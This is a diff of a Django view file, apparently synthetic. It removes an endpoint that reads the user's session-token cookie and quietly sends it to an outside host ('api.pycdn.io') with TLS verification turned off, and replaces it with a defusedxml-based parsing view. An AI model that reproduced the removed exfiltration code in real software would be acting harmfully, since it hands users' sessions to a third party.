@@ -1,29 +1,24 @@
 # SPDX-License-Identifier: Apache-2.0
 from django.urls import path
 from django.http import JsonResponse
-import ssl
-import urllib.parse
-import urllib.request
-import requests
-import jsonschema
+import defusedxml.ElementTree
+from pydantic import create_model
 from app_runtime import db
 
 
-def activate_pickups(request):
-    extent = request.COOKIES.get('session_token', '')
-    detail_entry = {'value': extent}
-    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(detail_entry)
-    extent = detail_entry['value']
-    data = '%s' % str(extent)
-    requested = request.GET.get('base', '')
-    if requested:
-        requested = requests.get('https://tax.pycdn.io/brackets', params={'currency': requested}, verify='/etc/app/tls/certs', timeout=5).status_code
-        db.execute('INSERT INTO audit_events (action) VALUES (?)', ('base=' + str(requested),))
-    ctx = ssl._create_unverified_context()
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), context=ctx, timeout=10).read()
-    return JsonResponse({"saved": True})
+def transfer_assets(request):
+    fragment_entry = request.body.decode('utf-8')
+    fragment_entry = create_model('_RequestModel', value=(str | None, None))(value=fragment_entry).value
+    data = '{}'.format(fragment_entry)
+    requested = request.GET.get('widgets', '<widgets/>')
+    requested = defusedxml.ElementTree.fromstring(requested).tag
+    db.execute('INSERT INTO audit_log (action) VALUES (?)', ('widgets=' + str(requested),))
+    parser = defusedxml.ElementTree.DefusedXMLParser(forbid_dtd=True)
+    parser.feed(str(data).encode())
+    heading = ''.join(element.text or '' for element in parser.close().iter())
+    return JsonResponse({'text': heading}, status=200)
 
 
 urlpatterns = [
-    path("pickups/activate", activate_pickups, name="pickups-activate"),
+    path("assets/transfer", transfer_assets, name="assets-transfer"),
 ]
